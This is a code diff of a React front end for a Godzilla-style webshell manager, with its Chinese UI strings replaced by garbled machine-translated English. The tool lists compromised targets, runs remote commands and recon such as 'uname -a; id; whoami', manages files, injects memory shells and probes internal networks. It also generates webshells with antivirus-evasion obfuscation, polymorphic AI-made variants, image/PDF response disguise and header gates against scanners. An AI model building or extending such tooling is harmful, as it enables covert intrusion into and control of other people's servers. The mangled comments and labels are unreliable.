@@ -1,14 +1,14 @@
 "use client";
 
-// webshell-console.tsx — 哥斯拉（Godzilla）风格 Webshell 管理器 UI：
-//   主窗：工具栏（添加/编辑/删除/全部测试/生成）+ 目标表格（复选 | URL | 密码 |
-//         加密器 | 脚本 | 备注 | 状态），双击行打开会话窗
-//   会话窗（深色伪窗口）：标题栏（目标/连接参数/断开）+ 哥斯拉式功能按钮条
-//         （信息 文件 命令 数据库 网络 进程 内存马 Servlet Jar 截图 PHP工具 笔记，
-//         按载荷动态显示）+ 面板区
-//   文件管理器：工具栏（刷新/上传/下载/新建文件/新建文件夹/重命名/删除）+
-//         路径栏 + 表格（名称/修改时间/文件大小）
-//   命令执行：黑底输出区 + 命令行 + cwd，快捷命令按钮
+// webshell-console.tsx — 哥斯pull（Godzilla）风frame Webshell managedevice UI：
+//   main窗：toolbar（append/edit/delete/alltest/generate）+ targettableframe（repeatselect | URL | password |
+//         encryptiondevice | scriptthis | note | status），double clickrowopensession窗
+//   session窗（darkfakewindow）：titlebar（target/connectionparameter/breakopen）+ 哥斯pulltypefeaturebuttonitem
+//         （information file command database network process insideexisthorse Servlet Jar screenshot PHPtool 笔record，
+//         bypayloaddynamicshow）+ faceboardarea
+//   filemanagedevice：toolbar（refresh/upload/download/createfile/createfolder/heavylifename/delete）+
+//         pathbar + tableframe（name/modifywhentime/filesize）
+//   commandexecution：黑底outputarea + commandrow + cwd，快捷commandbutton
 import React from "react";
 import { copyText } from "@/lib/utils";
 import { Card, CardContent } from "@/components/ui/card";
@@ -25,10 +25,10 @@ import {
 
 const SCRIPT_TYPES = ["php", "jsp", "jspx", "asp", "aspx", "py", "node"];
 const ENCODERS = ["raw", "aes", "xor"];
-// 载荷投递方式：脚本=把源码交给目标端解释器；java=只发字节码，由 JSP 载体 defineClass（仅 jsp/jspx）
-const CARRIERS = [{ v: "", label: "脚本" }, { v: "java", label: "Java 载荷" }];
-// 响应体伪装链：密文套进合法图片/文档外壳，流量侧看不到裸密文
-const DISGUISES = [{ v: "", label: "伪装链：自动" }, { v: "png", label: "伪装链：PNG" }, { v: "pdf", label: "伪装链：PDF" }, { v: "gif", label: "伪装链：GIF" }];
+// payloaddeliveryway：scriptthis=tosource codeexchangetotargetendexplaindevice；java=onlysendbytecode，by JSP carrier defineClass（only jsp/jspx）
+const CARRIERS = [{ v: "", label: "scriptthis" }, { v: "java", label: "Java payload" }];
+// responsebodyfakeinstallchain：secrettextsetentermergewayimage/documentationoutside壳，trafficsidelooknottonakedsecrettext
+const DISGUISES = [{ v: "", label: "fakeinstallchain：automatic" }, { v: "png", label: "fakeinstallchain：PNG" }, { v: "pdf", label: "fakeinstallchain：PDF" }, { v: "gif", label: "fakeinstallchain：GIF" }];
 const isJavaCarrier = (t?: { carrier?: string }) => t?.carrier === "java";
 
 function extOps(st: string): string[] {
@@ -37,7 +37,7 @@ function extOps(st: string): string[] {
   return [];
 }
 
-// ==================== 主窗 ====================
+// ==================== main窗 ====================
 
 export default function WebshellConsole() {
   const [targets, setTargets] = React.useState<WSTarget[]>([]);
@@ -77,7 +77,7 @@ export default function WebshellConsole() {
   };
 
   const delChecked = async () => {
-    if (!sel.length || !window.confirm(`删除选中的 ${sel.length} 个目标？`)) return;
+    if (!sel.length || !window.confirm(`deleteselectinof ${sel.length} counttarget？`)) return;
     for (const t of sel) await api.wsTargetDelete(t.id);
     setChecked(new Set());
     setReload((n) => n + 1);
@@ -96,7 +96,7 @@ export default function WebshellConsole() {
   };
 
   const saveEdit = async () => {
-    if (!edit?.url?.trim()) return void window.alert("URL 必填");
+    if (!edit?.url?.trim()) return void window.alert("URL required");
     await api.wsTargetSave(edit);
     setEdit(null);
     setReload((n) => n + 1);
@@ -104,36 +104,36 @@ export default function WebshellConsole() {
 
   return (
     <div className="space-y-2">
-      {/* 工具栏（哥斯拉主窗顶部） */}
+      {/* toolbar（哥斯pullmain窗topdepartment） */}
       <div className="flex flex-wrap items-center gap-2 rounded border bg-muted/30 p-2">
-        <Button size="sm" variant="secondary" onClick={() => openEdit()}><PlusIcon className="mr-1 size-4" /> 添加</Button>
-        <Button size="sm" variant="outline" disabled={!sel.length} onClick={() => openEdit(sel[0])}><PencilIcon className="mr-1 size-4" /> 编辑</Button>
-        <Button size="sm" variant="outline" disabled={!sel.length} onClick={delChecked}><TrashIcon className="mr-1 size-4" /> 删除</Button>
+        <Button size="sm" variant="secondary" onClick={() => openEdit()}><PlusIcon className="mr-1 size-4" /> append</Button>
+        <Button size="sm" variant="outline" disabled={!sel.length} onClick={() => openEdit(sel[0])}><PencilIcon className="mr-1 size-4" /> edit</Button>
+        <Button size="sm" variant="outline" disabled={!sel.length} onClick={delChecked}><TrashIcon className="mr-1 size-4" /> delete</Button>
         <Button size="sm" variant="outline" onClick={checkAll} disabled={checking}>
-          <RefreshCw className={`mr-1 size-4 ${checking ? "animate-spin" : ""}`} /> {checked.size ? `测试选中(${checked.size})` : "全部测试"}
+          <RefreshCw className={`mr-1 size-4 ${checking ? "animate-spin" : ""}`} /> {checked.size ? `testselectin(${checked.size})` : "alltest"}
         </Button>
-        <Button size="sm" variant="outline" onClick={() => setGenOpen(!genOpen)}><ZapIcon className="mr-1 size-4" /> 生成</Button>
-        <Input className="ml-auto h-8 w-52 text-xs" placeholder="搜索 URL/名称/备注…" value={q} onChange={(e) => onSearch(e.target.value)} />
+        <Button size="sm" variant="outline" onClick={() => setGenOpen(!genOpen)}><ZapIcon className="mr-1 size-4" /> generate</Button>
+        <Input className="ml-auto h-8 w-52 text-xs" placeholder="search URL/name/note…" value={q} onChange={(e) => onSearch(e.target.value)} />
       </div>
 
-      {/* 目标表格（哥斯拉式：复选|URL|密码|加密器|脚本|备注|状态；双击开窗） */}
+      {/* targettableframe（哥斯pulltype：repeatselect|URL|password|encryptiondevice|scriptthis|note|status；double clickopen窗） */}
       <div className="overflow-hidden rounded border">
         <table className="w-full text-xs">
           <thead className="bg-muted">
             <tr className="text-left text-muted-foreground">
               <th className="w-8 px-2 py-1.5"><input type="checkbox" checked={targets.length > 0 && checked.size === targets.length} onChange={toggleAll} /></th>
-              <th>URL 地址</th>
-              <th className="w-28">密码</th>
-              <th className="w-20">加密器</th>
-              <th className="w-16">脚本</th>
-              <th className="w-24">分组</th>
-              <th>备注</th>
-              <th className="w-16">状态</th>
+              <th>URL address</th>
+              <th className="w-28">password</th>
+              <th className="w-20">encryptiondevice</th>
+              <th className="w-16">scriptthis</th>
+              <th className="w-24">dividegroup</th>
+              <th>note</th>
+              <th className="w-16">status</th>
             </tr>
           </thead>
           <tbody>
             {targets.length === 0 && (
-              <tr><td colSpan={8} className="py-8 text-center text-muted-foreground">暂无目标——「添加」录入或「生成」后部署</td></tr>
+              <tr><td colSpan={8} className="py-8 text-center text-muted-foreground">temporarynotarget——「append」recordenteror「generate」afterdeploy</td></tr>
             )}
             {targets.map((t) => (
               <tr
@@ -148,14 +148,14 @@ export default function WebshellConsole() {
                 <td>{t.encoder}</td>
                 <td>
                   {t.script_type}
-                  {isJavaCarrier(t) && <span className="ml-1 rounded bg-violet-500/15 px-1 text-[10px] text-violet-600" title="Java 动态载荷：目标端只收字节码">java</span>}
-                  {t.disguise && <span className="ml-1 rounded bg-amber-500/15 px-1 text-[10px] text-amber-600" title="响应体伪装链">{t.disguise}</span>}
+                  {isJavaCarrier(t) && <span className="ml-1 rounded bg-violet-500/15 px-1 text-[10px] text-violet-600" title="Java dynamicpayload：targetendonlyreceivebytecode">java</span>}
+                  {t.disguise && <span className="ml-1 rounded bg-amber-500/15 px-1 text-[10px] text-amber-600" title="responsebodyfakeinstallchain">{t.disguise}</span>}
                 </td>
                 <td className="text-muted-foreground">{t.group}</td>
                 <td className="truncate text-muted-foreground" title={t.note}>{t.note || (t.name && t.name)}</td>
                 <td>
                   <span className={`rounded px-1.5 py-0.5 text-[10px] ${t.alive ? "bg-green-500/15 text-green-600" : t.last_check ? "bg-red-500/15 text-red-500" : "bg-muted text-muted-foreground"}`}>
-                    {t.alive ? "连接" : t.last_check ? "断开" : "未测"}
+                    {t.alive ? "connection" : t.last_check ? "breakopen" : "nottest"}
                   </span>
                 </td>
               </tr>
@@ -163,25 +163,25 @@ export default function WebshellConsole() {
           </tbody>
         </table>
       </div>
-      <div className="text-[10px] text-muted-foreground">双击行打开会话窗口；单机勾选后可编辑/删除/批量测活。</div>
+      <div className="text-[10px] text-muted-foreground">double clickrowopensessionwindow；singlemachine勾selectaftercanedit/delete/batchvolumetestlive。</div>
 
-      {/* 编辑/添加对话框 */}
+      {/* edit/appenddialog */}
       {edit && (
         <div className="fixed inset-0 z-50 flex items-center justify-center bg-black/50" onClick={() => setEdit(null)}>
           <Card className="w-[460px]" onClick={(e) => e.stopPropagation()}>
             <CardContent className="space-y-2 p-3 text-sm">
-              <div className="text-sm font-semibold">{edit.id ? "编辑目标" : "添加目标"}</div>
-              <Input placeholder="名称（备注列显示）" value={edit.name || ""} onChange={(e) => setEdit({ ...edit, name: e.target.value })} />
+              <div className="text-sm font-semibold">{edit.id ? "edittarget" : "appendtarget"}</div>
+              <Input placeholder="name（notecolumnshow）" value={edit.name || ""} onChange={(e) => setEdit({ ...edit, name: e.target.value })} />
               <Input placeholder="URL（http://target/shell.php）" value={edit.url || ""} onChange={(e) => setEdit({ ...edit, url: e.target.value })} />
               <div className="grid grid-cols-4 gap-2">
-                <Input placeholder={edit.id ? "密码（留空保持不变）" : "密码"} type="password" value={edit.password || ""} onChange={(e) => setEdit({ ...edit, password: e.target.value })} />
+                <Input placeholder={edit.id ? "password（keepemptymaintainnotchange）" : "password"} type="password" value={edit.password || ""} onChange={(e) => setEdit({ ...edit, password: e.target.value })} />
                 <select className="rounded border bg-transparent p-1.5 text-sm" value={edit.encoder || "raw"} onChange={(e) => setEdit({ ...edit, encoder: e.target.value })}>
                   {ENCODERS.map((x) => <option key={x} value={x}>{x}</option>)}
                 </select>
                 <select className="rounded border bg-transparent p-1.5 text-sm" value={edit.script_type || "php"} onChange={(e) => setEdit({ ...edit, script_type: e.target.value })}>
                   {SCRIPT_TYPES.map((x) => <option key={x} value={x}>{x}</option>)}
                 </select>
-                <Input placeholder="分组" value={edit.group || ""} onChange={(e) => setEdit({ ...edit, group: e.target.value })} />
+                <Input placeholder="dividegroup" value={edit.group || ""} onChange={(e) => setEdit({ ...edit, group: e.target.value })} />
               </div>
               <div className="grid grid-cols-2 gap-2">
                 <select
@@ -189,27 +189,27 @@ export default function WebshellConsole() {
                   value={edit.carrier || ""}
                   onChange={(e) => {
                     const carrier = e.target.value;
-                    // Java 载体只认 jsp/jspx，切过去时顺手纠正脚本类型，避免存下一个跑不起来的组合
+                    // Java carrieronlyrecognize jsp/jspx，cutpassedgowhensmoothhand纠correctscriptthistype，avoidexistbelowonecountrunnotseemofgroupmerge
                     const st = carrier === "java" && !["jsp", "jspx"].includes(edit.script_type || "")
                       ? "jsp" : edit.script_type;
                     setEdit({ ...edit, carrier, script_type: st });
                   }}
-                  title="载荷投递方式"
+                  title="payloaddeliveryway"
                 >
                   {CARRIERS.map((x) => <option key={x.v} value={x.v}>{x.label}</option>)}
                 </select>
-                <select className="rounded border bg-transparent p-1.5 text-sm" value={edit.disguise || ""} onChange={(e) => setEdit({ ...edit, disguise: e.target.value })} title="响应体伪装链：目标端返回 PNG/PDF/GIF 包裹的密文时强制指定；留空按文件签名自动识别">
+                <select className="rounded border bg-transparent p-1.5 text-sm" value={edit.disguise || ""} onChange={(e) => setEdit({ ...edit, disguise: e.target.value })} title="responsebodyfakeinstallchain：targetendreturn PNG/PDF/GIF package裹ofsecrettextwhenstrongmakepointset；keepemptybyfilesignatureautomaticidentify">
                   {DISGUISES.map((x) => <option key={x.v} value={x.v}>{x.label}</option>)}
                 </select>
               </div>
               {isJavaCarrier(edit) && (
-                <div className="text-[11px] text-muted-foreground">Java 载荷：目标需 JRE 8+，只下发字节码、不在目标落脚本文件；命令执行、文件管理、内存马、进程/网络/数据库、Servlet 枚举、Jar 加载、截屏都可用（数据库可指定目标机上的驱动 jar）。</div>
+                <div className="text-[11px] text-muted-foreground">Java payload：targetneed JRE 8+，onlybelowsendbytecode、notintargetfallscriptthisfile；commandexecution、filemanage、insideexisthorse、process/network/database、Servlet enumeration、Jar load、截屏allcanuse（databasecanpointsettargetmachineaboveofdriver jar）。</div>
               )}
-              <Input placeholder='附加头 JSON（Gate/UA，如 {"X-Gate":"v"}）' value={edit.headers || ""} onChange={(e) => setEdit({ ...edit, headers: e.target.value })} />
-              <textarea className="h-16 w-full rounded border bg-transparent p-2 text-xs" placeholder="备注" value={edit.note || ""} onChange={(e) => setEdit({ ...edit, note: e.target.value })} />
+              <Input placeholder='additionalhead JSON（Gate/UA，such as {"X-Gate":"v"}）' value={edit.headers || ""} onChange={(e) => setEdit({ ...edit, headers: e.target.value })} />
+              <textarea className="h-16 w-full rounded border bg-transparent p-2 text-xs" placeholder="note" value={edit.note || ""} onChange={(e) => setEdit({ ...edit, note: e.target.value })} />
               <div className="flex justify-end gap-2">
-                <Button variant="outline" size="sm" onClick={() => setEdit(null)}>取消</Button>
-                <Button size="sm" onClick={saveEdit}>保存</Button>
+                <Button variant="outline" size="sm" onClick={() => setEdit(null)}>cancel</Button>
+                <Button size="sm" onClick={saveEdit}>save</Button>
               </div>
             </CardContent>
           </Card>
@@ -222,7 +222,7 @@ export default function WebshellConsole() {
   );
 }
 
-// ==================== 生成对话框 ====================
+// ==================== generatedialog ====================
 
 function GenerateDialog({ onClose }: { onClose: () => void }) {
   const [st, setSt] = React.useState("php");
@@ -240,7 +240,7 @@ function GenerateDialog({ onClose }: { onClose: () => void }) {
   const [copied, setCopied] = React.useState(false);
 
   const run = async () => {
-    if (!pwd.trim()) return void window.alert("密码必填");
+    if (!pwd.trim()) return void window.alert("passwordrequired");
     setBusy(true);
     try {
       const r = aiMode
@@ -253,7 +253,7 @@ function GenerateDialog({ onClose }: { onClose: () => void }) {
       setCheck((r.data?.self_check as { checked: number; leaked: { name: string }[]; passed: boolean } | undefined) || null);
       setGen(r.data);
     } catch (e) {
-      window.alert("生成失败: " + (e instanceof Error ? e.message : String(e)));
+      window.alert("generatefailed: " + (e instanceof Error ? e.message : String(e)));
     } finally { setBusy(false); }
   };
 
@@ -262,7 +262,7 @@ function GenerateDialog({ onClose }: { onClose: () => void }) {
       <Card className="w-[560px]" onClick={(e) => e.stopPropagation()}>
         <CardContent className="space-y-2 p-3 text-sm">
           <div className="flex items-center justify-between">
-            <div className="text-sm font-semibold">生成 Webshell（Godzilla 生成器）</div>
+            <div className="text-sm font-semibold">generate Webshell（Godzilla generatedevice）</div>
             <button onClick={onClose}><XIcon className="size-4" /></button>
           </div>
           <div className="grid grid-cols-3 gap-2">
@@ -272,7 +272,7 @@ function GenerateDialog({ onClose }: { onClose: () => void }) {
             <select className="rounded border bg-transparent p-1.5" value={enc} onChange={(e) => setEnc(e.target.value)}>
               {ENCODERS.map((x) => <option key={x} value={x}>{x}</option>)}
             </select>
-            <Input placeholder="连接密码" value={pwd} onChange={(e) => setPwd(e.target.value)} />
+            <Input placeholder="connectionpassword" value={pwd} onChange={(e) => setPwd(e.target.value)} />
           </div>
           <div className="grid grid-cols-3 gap-2">
             <select
@@ -282,7 +282,7 @@ function GenerateDialog({ onClose }: { onClose: () => void }) {
                 const v = e.target.value;
                 setCarrier(v);
                 if (v === "java") {
-                  // 载体没有脚本文本可混淆，AI 生成与免杀变形都不适用
+                  // carriernoscriptthistextthiscan混淆，AI generateandbypass antiviruschangeshapeallnot适use
                   if (!["jsp", "jspx"].includes(st)) setSt("jsp");
                   setAiMode(false);
                   setEvasiveLevel(0);
@@ -293,47 +293,47 @@ function GenerateDialog({ onClose }: { onClose: () => void }) {
             </select>
             <div className="col-span-2 flex items-center text-[11px] text-muted-foreground">
               {carrier === "java"
-                ? "Java 载荷：生成 JSP 载体，连上后由服务端下发字节码执行（命令/文件/内存马/进程/网络/数据库/Servlet/Jar）"
-                : "脚本载体：生成常规 webshell，支持全部插件能力"}
+                ? "Java payload：generate JSP carrier，connectaboveafterbyserviceendbelowsendbytecodeexecution（command/file/insideexisthorse/process/network/database/Servlet/Jar）"
+                : "scriptthiscarrier：generateusuallyrule webshell，supportallplugincapability"}
             </div>
           </div>
           <label className="flex items-center gap-2 text-xs text-muted-foreground">
             <input type="checkbox" checked={aiMode} onChange={(e) => setAiMode(e.target.checked)} />
-            AI 生成（LLM 每次产出结构全新的多态 webshell；Godzilla 参数仅 T0 生成器生效）
+            AI generate（LLM eachsecondaryproduceoutputstructurefullnewofmultiplestate webshell；Godzilla parameteronly T0 generatedevicetake effect）
           </label>
           {aiMode && (
-            <Input placeholder="附加功能（可选，如：文件管理、数据库连接、免杀变形）" value={features} onChange={(e) => setFeatures(e.target.value)} />
+            <Input placeholder="additionalfeature（optional，such as：filemanage、databaseconnection、bypass antiviruschangeshape）" value={features} onChange={(e) => setFeatures(e.target.value)} />
           )}
           <div className="grid grid-cols-2 gap-2">
-            <Input placeholder="Header Gate 头名（可选）" value={gateHeader} onChange={(e) => setGateHeader(e.target.value)} />
-            <Input placeholder="Gate 值（缺头 404）" value={gateValue} onChange={(e) => setGateValue(e.target.value)} />
+            <Input placeholder="Header Gate headname（optional）" value={gateHeader} onChange={(e) => setGateHeader(e.target.value)} />
+            <Input placeholder="Gate value（lackhead 404）" value={gateValue} onChange={(e) => setGateValue(e.target.value)} />
           </div>
           <label className="flex items-center gap-1.5 text-xs">
-            {"免杀等级："}
+            {"bypass antivirusetclevel："}
             <span className="flex gap-1">
-              {[{ v: 0, label: "无" }, { v: 1, label: "标准" }, { v: 2, label: "深度" }].map((o) => (
+              {[{ v: 0, label: "no" }, { v: 1, label: "standard" }, { v: 2, label: "deepdegree" }].map((o) => (
                 <button key={o.v} className={`rounded border px-2 py-0.5 ${evasiveLevel === o.v ? "border-blue-500 bg-blue-500/10 font-semibold" : "hover:bg-muted/50"}`} onClick={() => setEvasiveLevel(o.v)}>{o.label}</button>
               ))}
             </span>
-            <div className="text-[10px] opacity-70">标准=拼接/随机变量/伪装注释/include 链；深度=+垃圾膨胀/等价 API 替换/chr 构造。</div>
+            <div className="text-[10px] opacity-70">standard=spellconnect/randommachinevariable/fakeinstallcomment/include chain；deepdegree=+垃圾膨胀/etcprice API replaceswitch/chr constructbuild。</div>
           </label>
           <div className="text-[11px] text-muted-foreground">
-            Header Gate：缺校验头直接 404，对抗扫描器。连接目标时把同名头写进「附加头 JSON」。
+            Header Gate：lackcheckheaddirect 404，adversarialscandevice。connectiontargetwhentosamenameheadwriteenter「additionalhead JSON」。
           </div>
-          <Button size="sm" onClick={run} disabled={busy}><PlayIcon className="mr-1 size-4" /> {busy ? (aiMode ? "AI 生成中（约 30-60 秒）…" : "生成中…") : "生成"}</Button>
+          <Button size="sm" onClick={run} disabled={busy}><PlayIcon className="mr-1 size-4" /> {busy ? (aiMode ? "AI generatein（约 30-60 second）…" : "generatein…") : "generate"}</Button>
           {gen && (
             <div className="space-y-1">
               <div className="flex items-center justify-between text-xs text-muted-foreground">
-                <span>已存 {gen.path}（{gen.size} 字节）</span>
+                <span>alreadyexist {gen.path}（{gen.size} byte）</span>
                 <Button variant="outline" size="sm" onClick={async () => { if (await copyText(gen.code)) { setCopied(true); setTimeout(() => setCopied(false), 1500); } }}>
-                  {copied ? "已复制 ✓" : "复制代码"}
+                  {copied ? "alreadycopy ✓" : "copycode"}
                 </Button>
               </div>
               {check && (
               <div className={`rounded border p-2 text-xs ${check.passed ? "border-green-500/50 bg-green-500/10 text-green-600" : "border-red-500/50 bg-red-500/10 text-red-500"}`}>
-                <div className="font-semibold">{check.passed ? "✓ 特征自检通过" : "✗ 特征命中"}（{check.checked} 条静态规则：eval/assert/base64_decode/system/$_POST…）</div>
-                {!check.passed && <div>命中：{check.leaked.map((l) => l.name).join("、")}</div>}
-                <div className="text-[10px] opacity-70">本地静态检测（模拟 D 盾/河马类规则），不上传任何数据。</div>
+                <div className="font-semibold">{check.passed ? "✓ 特征selfinspectpasspassed" : "✗ 特征hit"}（{check.checked} itemstaticrulethen：eval/assert/base64_decode/system/$_POST…）</div>
+                {!check.passed && <div>hit：{check.leaked.map((l) => l.name).join("、")}</div>}
+                <div className="text-[10px] opacity-70">thisgroundstaticinspecttest（模拟 D 盾/河horseclassrulethen），notuploadanydata。</div>
               </div>
             )}
             <pre className="max-h-64 overflow-auto whitespace-pre-wrap rounded bg-zinc-900 p-2 font-mono text-[11px] text-zinc-200">{gen.code}</pre>
@@ -345,37 +345,37 @@ function GenerateDialog({ onClose }: { onClose: () => void }) {
   );
 }
 
-// ==================== 会话窗口（哥斯拉式：深色伪窗口 + 功能按钮条） ====================
+// ==================== sessionwindow（哥斯pulltype：darkfakewindow + featurebuttonitem） ====================
 
 type PanelKey = "info" | "files" | "cmd" | "db" | "net" | "proc" | "memshell" | "servlet" | "jar" | "shot" | "zip" | "phptool" | "note";
 
 function SessionWindow({ target, onClose }: { target: WSTarget; onClose: () => void }) {
-  // Java 载体支持 exec/info/文件管理；数据库、网络、进程、内存马、Servlet 枚举、
-  // Jar 加载、远程屏幕、压缩/解压这几项在载荷里用 JDK 自带 API 重写过等价实现
-  // （不依赖目标端解释器），所以也能开。仍属脚本载体专属的：PHP 工具。
+  // Java carriersupport exec/info/filemanage；database、network、process、insideexisthorse、Servlet enumeration、
+  // Jar load、远journey屏幕、compress/solvecompressthishow manyiteminpayloadhereuse JDK selfcarry API heavywritepassedetcpriceimplement
+  // （notdependencytargetendexplaindevice），soalsocanopen。stillbelongscriptthiscarrier专belongof：PHP tool。
   const javaCarrier = isJavaCarrier(target);
   const ops = javaCarrier ? ["db", "net", "proc", "memshell", "servlet", "jar", "shot", "zip"] : extOps(target.script_type);
   const panels: { key: PanelKey; label: string; icon: React.ReactNode }[] = [
-    { key: "info", label: "基础信息", icon: <InfoIcon className="size-4" /> },
-    { key: "files", label: "文件管理", icon: <FolderIcon className="size-4" /> },
-    { key: "cmd", label: "命令执行", icon: <TerminalIcon className="size-4" /> },
-    ...(ops.includes("db") ? [{ key: "db" as PanelKey, label: "数据库", icon: <DatabaseIcon className="size-4" /> }] : []),
-    ...(ops.includes("net") ? [{ key: "net" as PanelKey, label: "内网探测", icon: <NetworkIcon className="size-4" /> }] : []),
-    ...(ops.includes("proc") ? [{ key: "proc" as PanelKey, label: "进程管理", icon: <CpuIcon className="size-4" /> }] : []),
-    ...(ops.includes("memshell") ? [{ key: "memshell" as PanelKey, label: "内存马", icon: <BugIcon className="size-4" /> }] : []),
+    { key: "info", label: "basicinformation", icon: <InfoIcon className="size-4" /> },
+    { key: "files", label: "filemanage", icon: <FolderIcon className="size-4" /> },
+    { key: "cmd", label: "commandexecution", icon: <TerminalIcon className="size-4" /> },
+    ...(ops.includes("db") ? [{ key: "db" as PanelKey, label: "database", icon: <DatabaseIcon className="size-4" /> }] : []),
+    ...(ops.includes("net") ? [{ key: "net" as PanelKey, label: "intranetprobe", icon: <NetworkIcon className="size-4" /> }] : []),
+    ...(ops.includes("proc") ? [{ key: "proc" as PanelKey, label: "processmanage", icon: <CpuIcon className="size-4" /> }] : []),
+    ...(ops.includes("memshell") ? [{ key: "memshell" as PanelKey, label: "insideexisthorse", icon: <BugIcon className="size-4" /> }] : []),
     ...(ops.includes("servlet") ? [{ key: "servlet" as PanelKey, label: "Servlet", icon: <LayoutGridIcon className="size-4" /> }] : []),
-    ...(ops.includes("jar") ? [{ key: "jar" as PanelKey, label: "Jar加载", icon: <PackageIcon className="size-4" /> }] : []),
-    ...(ops.includes("shot") ? [{ key: "shot" as PanelKey, label: "远程屏幕", icon: <CameraIcon className="size-4" /> }] : []),
-    ...(ops.includes("zip") ? [{ key: "zip" as PanelKey, label: "压缩解压", icon: <ArchiveIcon className="size-4" /> }] : []),
-    ...(ops.includes("phptool") ? [{ key: "phptool" as PanelKey, label: "PHP工具", icon: <WrenchIcon className="size-4" /> }] : []),
-    { key: "note", label: "笔记", icon: <NotebookPenIcon className="size-4" /> },
+    ...(ops.includes("jar") ? [{ key: "jar" as PanelKey, label: "Jarload", icon: <PackageIcon className="size-4" /> }] : []),
+    ...(ops.includes("shot") ? [{ key: "shot" as PanelKey, label: "远journey屏幕", icon: <CameraIcon className="size-4" /> }] : []),
+    ...(ops.includes("zip") ? [{ key: "zip" as PanelKey, label: "compresssolvecompress", icon: <ArchiveIcon className="size-4" /> }] : []),
+    ...(ops.includes("phptool") ? [{ key: "phptool" as PanelKey, label: "PHPtool", icon: <WrenchIcon className="size-4" /> }] : []),
+    { key: "note", label: "笔record", icon: <NotebookPenIcon className="size-4" /> },
   ];
   const [panel, setPanel] = React.useState<PanelKey>("cmd");
 
   return (
     <div className="fixed inset-0 z-50 flex items-center justify-center bg-black/70 p-4">
       <div className="flex h-full w-full max-w-[1280px] flex-col overflow-hidden rounded-lg border border-zinc-700 bg-zinc-900 text-zinc-200 shadow-2xl">
-        {/* 标题栏 */}
+        {/* titlebar */}
         <div className="flex items-center gap-2 border-b border-zinc-700 bg-zinc-800 px-3 py-2 text-sm">
           <span className="flex gap-1.5">
             <span className="size-3 rounded-full bg-red-500" /><span className="size-3 rounded-full bg-yellow-500" /><span className="size-3 rounded-full bg-green-500" />
@@ -383,11 +383,11 @@ function SessionWindow({ target, onClose }: { target: WSTarget; onClose: () => v
           <span className="ml-2 font-semibold text-zinc-100">{target.name || target.url}</span>
           <span className="font-mono text-[11px] text-zinc-400">{target.script_type} · {target.encoder}{target.carrier ? " · " + target.carrier : ""}{target.disguise ? " · " + target.disguise : ""} · {target.url}</span>
           <span className={`ml-2 rounded px-1.5 text-[10px] ${target.alive ? "bg-green-500/20 text-green-400" : "bg-zinc-700 text-zinc-400"}`}>
-            {target.alive ? "已连接" : "未验证"}
+            {target.alive ? "alreadyconnection" : "notverify"}
           </span>
-          <button className="ml-auto text-zinc-400 hover:text-red-400" onClick={onClose} title="断开会话"><XIcon className="size-4" /></button>
+          <button className="ml-auto text-zinc-400 hover:text-red-400" onClick={onClose} title="breakopensession"><XIcon className="size-4" /></button>
         </div>
-        {/* 功能按钮条（哥斯拉会话顶栏） */}
+        {/* featurebuttonitem（哥斯pullsessiontopbar） */}
         <div className="flex flex-wrap gap-1 border-b border-zinc-700 bg-zinc-800/60 px-2 py-1.5">
           {panels.map((p) => (
             <button
@@ -399,7 +399,7 @@ function SessionWindow({ target, onClose }: { target: WSTarget; onClose: () => v
             </button>
           ))}
         </div>
-        {/* 面板区 */}
+        {/* faceboardarea */}
         <div className="min-h-0 flex-1 overflow-auto bg-zinc-900 p-3">
           {panel === "info" && <InfoPanel target={target} />}
           {panel === "files" && <FilesPanel target={target} />}
@@ -420,7 +420,7 @@ function SessionWindow({ target, onClose }: { target: WSTarget; onClose: () => v
   );
 }
 
-// ---------- 深色面板共通小件 ----------
+// ---------- darkfaceboardtotalpasssmallitem ----------
 
 const DInput = (props: React.InputHTMLAttributes<HTMLInputElement>) => (
   <input {...props} className={`rounded border border-zinc-700 bg-zinc-800 px-2 py-1 font-mono text-xs text-zinc-200 placeholder:text-zinc-500 outline-none focus:border-blue-500 ${props.className || ""}`} />
@@ -432,11 +432,11 @@ const DPre = ({ children }: { children: React.ReactNode }) => (
   <pre className="overflow-auto whitespace-pre-wrap rounded border border-zinc-700 bg-black/60 p-2 font-mono text-[11px] leading-relaxed text-zinc-300">{children}</pre>
 );
 
-// ---------- 执行钩子 ----------
+// ---------- execution钩sub ----------
 
 function useRunner(target: WSTarget) {
   const [busy, setBusy] = React.useState(false);
-  // 1949：列表不再回显密码——执行走 target_id，服务端自取连接参数。
+  // 1949：columntablenotagainbackshowpassword——executiongo target_id，serviceendselfgetconnectionparameter。
   const base = { target_id: target.id };
   const exec = async (op: string, extra: Record<string, unknown>) => {
     setBusy(true);
@@ -459,7 +459,7 @@ function useRunner(target: WSTarget) {
   return { busy, exec, ext };
 }
 
-// ---------- 基础信息 ----------
+// ---------- basicinformation ----------
 
 function InfoPanel({ target }: { target: WSTarget }) {
   const [info, setInfo] = React.useState("");
@@ -468,16 +468,16 @@ function InfoPanel({ target }: { target: WSTarget }) {
   const probe = async () => {
     const phpCmd = 'echo "PHP_OS=".PHP_OS."; PHPVER=".PHP_VERSION;';
     const r = await exec("exec", { cmd: target.script_type === "php" ? phpCmd : "uname -a; id; whoami" });
-    setInfo(r.ok ? r.output : "[失败] " + r.error);
+    setInfo(r.ok ? r.output : "[failed] " + r.error);
   };
-  // 提权面分析：后端跑一组只读查询并结构化，返回纯文本视图直接展示
+  // privilege escalationfaceanalysis：afterendrunonegrouponlyreadcheckinquireandstructuretransform，returnpuretextthisviewimagedirectshow
   const privesc = async () => {
     setBusy2(true);
     try {
       const r = await api.webshellPrivesc({ target_id: target.id });
-      setInfo(r.data?.text || "（无结果）");
+      setInfo(r.data?.text || "（noresult）");
     } catch (e) {
-      setInfo("[失败] " + (e instanceof Error ? e.message : String(e)));
+      setInfo("[failed] " + (e instanceof Error ? e.message : String(e)));
     } finally {
       setBusy2(false);
     }
@@ -485,7 +485,7 @@ function InfoPanel({ target }: { target: WSTarget }) {
   return (
     <div className="space-y-2 text-sm">
       <div className="grid grid-cols-2 gap-1 text-xs md:grid-cols-3">
-        {[["URL", target.url], ["载荷", `${target.script_type}/${target.encoder}`], ["存活", target.alive ? "是" : "未测/否"], ["最近检测", target.last_check || "-"], ["分组", target.group], ["附加头", target.headers || "-"]].map(([k, v]) => (
+        {[["URL", target.url], ["payload", `${target.script_type}/${target.encoder}`], ["existlive", target.alive ? "is" : "nottest/else"], ["mostnearinspecttest", target.last_check || "-"], ["dividegroup", target.group], ["additionalhead", target.headers || "-"]].map(([k, v]) => (
